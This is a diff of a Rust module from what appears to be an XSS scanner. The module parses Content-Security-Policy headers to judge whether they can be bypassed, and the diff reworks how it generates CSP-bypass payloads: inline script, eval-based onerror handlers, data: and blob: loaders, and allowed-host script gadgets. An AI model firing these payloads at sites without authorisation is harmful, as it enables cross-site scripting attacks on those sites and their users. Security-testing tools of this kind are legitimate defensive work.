@@ -5,13 +5,13 @@
 //! - `unsafe-eval`: eval()-based execution
 //! - Missing `base-uri`: `<base>` tag injection to redirect relative URLs
 //! - Missing `object-src`: Plugin-based execution
-//! - Whitelisted CDN domains: JSONP/Angular/etc. gadgets on allowed origins
-//!   (sourced from [`crate::payload::gadget_db`])
+//! - An allowed host that serves a script gadget ([`crate::payload::gadget_db`])
 //! - `data:` scheme allowed in script-src
-//! - `strict-dynamic` with nonce/hash: DOM script-gadget injection + nonce reuse
+//! - `strict-dynamic` with a nonce: nonce reuse
 //! - `require-trusted-types-for` / `trusted-types`: parsed for awareness so a
 //!   nonce/hash-only CSP is classified hardened-vs-gadget-bypassable
 
+use crate::payload::gadget_db::{ScriptGadget, gadgets_allowed_by};
 use crate::scanning::markers;
 
 /// Parsed CSP directives relevant to XSS bypass.
@@ -68,10 +68,27 @@ impl CspAnalysis {
         !self.nonce_values.is_empty() || !self.hash_values.is_empty()
     }
 
-    /// `true` when the script policy is realistically defeatable by a script
-    /// gadget: `unsafe-inline`/`unsafe-eval` (trivially), a `strict-dynamic`
-    /// policy (DOM script-gadget), or a whitelisted host that serves a known
-    /// JSONP/gadget endpoint.
+    /// Whether an injected handler or inline `<script>` runs: a nonce, a hash or
+    /// `'strict-dynamic'` turns `'unsafe-inline'` off.
+    pub(crate) fn runs_inline(&self) -> bool {
+        self.missing_script_src
+            || self.report_only
+            || (self.has_unsafe_inline
+                && !self.has_strict_dynamic
+                && !self.is_nonce_or_hash_based())
+    }
+
+    /// The gadgets the policy lets an injected `<script src>` load.
+    fn gadgets(&self) -> impl Iterator<Item = &'static ScriptGadget> {
+        self.whitelisted_domains
+            .iter()
+            .filter(|_| !self.has_strict_dynamic)
+            .flat_map(|source| gadgets_allowed_by(source))
+    }
+
+    /// `true` when the script policy is realistically defeatable: it runs inline
+    /// script, allows a host that serves a known gadget, or pins a nonce under
+    /// `strict-dynamic` that may be predictable.
     ///
     /// A bare nonce/hash is deliberately *not* treated as bypassable here: a
     /// per-response random nonce is the hardened shape, and nonce reuse only
@@ -79,17 +96,7 @@ impl CspAnalysis {
     /// can't read off the header. (Under `strict-dynamic` we still emit a
     /// best-effort reuse payload, but that path is gated on `has_strict_dynamic`.)
     pub(crate) fn is_gadget_bypassable(&self) -> bool {
-        if self.missing_script_src || self.has_unsafe_inline || self.has_unsafe_eval {
-            return true;
-        }
-        if self.has_strict_dynamic {
-            return true;
-        }
-        self.whitelisted_domains.iter().any(|d| {
-            crate::payload::gadget_db::gadgets_for_host(d)
-                .next()
-                .is_some()
-        })
+        self.runs_inline() || self.has_strict_dynamic || self.gadgets().next().is_some()
     }
 
     /// `true` when `script-src` is a genuinely hardened nonce/hash policy with
@@ -329,7 +336,7 @@ fn apply_script_source(analysis: &mut CspAnalysis, v: &str) {
     }
     // Collect whitelisted domains (not keywords). Nonce/hash tokens start with
     // `'` so they're excluded here too.
-    if !lower.starts_with('\'') && lower != "data:" && lower != "blob:" && lower != "*" {
+    if !lower.starts_with('\'') && lower != "data:" && lower != "blob:" {
         analysis.whitelisted_domains.push(v.to_string());
     }
 }
@@ -364,6 +371,16 @@ fn parse_hash_token(token: &str, lower: &str) -> Option<String> {
 /// policies carry one or two.
 const MAX_NONCE_PAYLOADS: usize = 4;
 
+/// Most script gadgets sent to one parameter. They differ only in the host that
+/// serves the script, and every one was seen to run.
+const MAX_GADGET_PAYLOADS: usize = 3;
+
+/// Whether `payload` runs under a policy that blocks inline script, by loading a
+/// script that the policy allows.
+pub(crate) fn loads_allowed_script(payload: &str) -> bool {
+    payload.starts_with("<script src=")
+}
+
 /// Generate CSP bypass payloads based on CSP analysis.
 pub(crate) fn get_csp_bypass_payloads(analysis: &CspAnalysis) -> Vec<String> {
     let class_marker = markers::class_marker();
@@ -381,7 +398,11 @@ pub(crate) fn get_csp_bypass_payloads(analysis: &CspAnalysis) -> Vec<String> {
     }
 
     // unsafe-inline: direct inline script/event handler execution
-    if analysis.has_unsafe_inline {
+    if analysis.runs_inline() {
+        // A report-only policy blocks nothing: the catalog runs as it is.
+        if analysis.report_only {
+            return payloads;
+        }
         payloads.push(format!("<script class={}>alert(1)</script>", class_marker));
         payloads.push(format!(
             "<img src=x onerror=alert(1) class={}>",
@@ -392,48 +413,56 @@ pub(crate) fn get_csp_bypass_payloads(analysis: &CspAnalysis) -> Vec<String> {
             "<div onmouseover=alert(1) class={}>hover</div>",
             class_marker
         ));
+        // These need inline script themselves, so neither source helps alone.
+        if analysis.has_unsafe_eval {
+            payloads.push(format!(
+                "<img src=x onerror=eval('alert(1)') class={}>",
+                class_marker
+            ));
+            payloads.push(format!(
+                "<img src=x onerror=setTimeout('alert(1)') class={}>",
+                class_marker
+            ));
+            payloads.push(format!(
+                "<img src=x onerror=Function('alert(1)')() class={}>",
+                class_marker
+            ));
+            payloads.push(format!(
+                "<img src=x onerror=new(Function)('alert(1)')() id={}>",
+                id_marker
+            ));
+        }
+        if analysis.allows_blob_scheme {
+            payloads.push(format!(
+                "<script class={}>{{var b=new Blob(['alert(1)'],{{type:'text/javascript'}});var u=URL.createObjectURL(b);var s=document.createElement('script');s.src=u;document.head.appendChild(s)}}</script>",
+                class_marker
+            ));
+        }
+    } else {
+        // Strict-dynamic turns scheme and host sources off alike.
+        if analysis.allows_data_scheme && !analysis.has_strict_dynamic {
+            payloads.push(format!(
+                "<script src=data:text/javascript,alert(1) class={}></script>",
+                class_marker
+            ));
+        }
+        // Collected before formatting: a hostile `<meta>` policy can list
+        // ~1M hosts that all allow the same gadget.
+        let mut picked: Vec<&ScriptGadget> = Vec::new();
+        for gadget in analysis.gadgets() {
+            if !picked.iter().any(|g| std::ptr::eq(*g, gadget)) {
+                picked.push(gadget);
+                if picked.len() == MAX_GADGET_PAYLOADS {
+                    break;
+                }
+            }
+        }
+        payloads.extend(picked.into_iter().map(ScriptGadget::payload));
     }
 
-    // unsafe-eval: eval-based payloads
-    if analysis.has_unsafe_eval {
-        payloads.push(format!(
-            "<img src=x onerror=eval('alert(1)') class={}>",
-            class_marker
-        ));
-        payloads.push(format!(
-            "<img src=x onerror=setTimeout('alert(1)') class={}>",
-            class_marker
-        ));
-        payloads.push(format!(
-            "<img src=x onerror=Function('alert(1)')() class={}>",
-            class_marker
-        ));
-        payloads.push(format!(
-            "<img src=x onerror=new(Function)('alert(1)')() id={}>",
-            id_marker
-        ));
-    }
-
-    // data: scheme allowed → script src with data URI
     if analysis.allows_data_scheme {
         payloads.push(format!(
-            "<script src=\"data:text/javascript,alert(1)\" class={}></script>",
-            class_marker
-        ));
-        payloads.push(format!(
-            "<script src=\"data:;base64,YWxlcnQoMSk=\" class={}></script>",
-            class_marker
-        ));
-        payloads.push(format!(
             "<iframe src=\"data:text/html,<script>alert(1)</script>\" class={}></iframe>",
-            class_marker
-        ));
-    }
-
-    // blob: scheme allowed
-    if analysis.allows_blob_scheme {
-        payloads.push(format!(
-            "<script class={}>{{var b=new Blob(['alert(1)'],{{type:'text/javascript'}});var u=URL.createObjectURL(b);var s=document.createElement('script');s.src=u;document.head.appendChild(s)}}</script>",
             class_marker
         ));
     }
@@ -459,11 +488,7 @@ pub(crate) fn get_csp_bypass_payloads(analysis: &CspAnalysis) -> Vec<String> {
         ));
     }
 
-    // Script gadgets. `strict-dynamic` makes the browser *ignore* the host
-    // allowlist, so a plain `<script src=allowed-host>` no longer loads — only
-    // DOM script-gadgets (a trusted script creating the attacker script) and
-    // nonce reuse survive. Without `strict-dynamic`, a whitelisted host that
-    // serves a JSONP/gadget endpoint is directly loadable.
+    // `strict-dynamic` ignores hosts, so only a script with the right nonce loads.
     if analysis.has_strict_dynamic {
         // Nonce reuse: an injected <script> bearing a captured nonce executes
         // when that nonce is static / predictable / reflected into the sink.
@@ -492,29 +517,6 @@ pub(crate) fn get_csp_bypass_payloads(analysis: &CspAnalysis) -> Vec<String> {
                 nonce, id_marker
             ));
         }
-        // DOM script-gadgets that survive strict-dynamic.
-        for gadget in crate::payload::gadget_db::strict_dynamic_gadgets() {
-            payloads.push(markers::fill_markers(gadget.template));
-        }
-    } else {
-        // Host-allowlist CSP: emit the gadgets whose host pattern matches an
-        // allowed origin (replaces the former hardcoded CDN branches).
-        // Gadgets are collected before formatting: a hostile `<meta>` policy
-        // can list ~1M matching hosts, and one formatted payload per
-        // host × gadget held hundreds of MB until the final dedup.
-        let mut picked: Vec<&crate::payload::gadget_db::ScriptGadget> = Vec::new();
-        for domain in &analysis.whitelisted_domains {
-            for gadget in crate::payload::gadget_db::gadgets_for_host(domain) {
-                if !picked.iter().any(|g| std::ptr::eq(*g, gadget)) {
-                    picked.push(gadget);
-                }
-            }
-        }
-        payloads.extend(
-            picked
-                .into_iter()
-                .map(|g| markers::fill_markers(g.template)),
-        );
     }
 
     dedup_preserve_order(payloads)
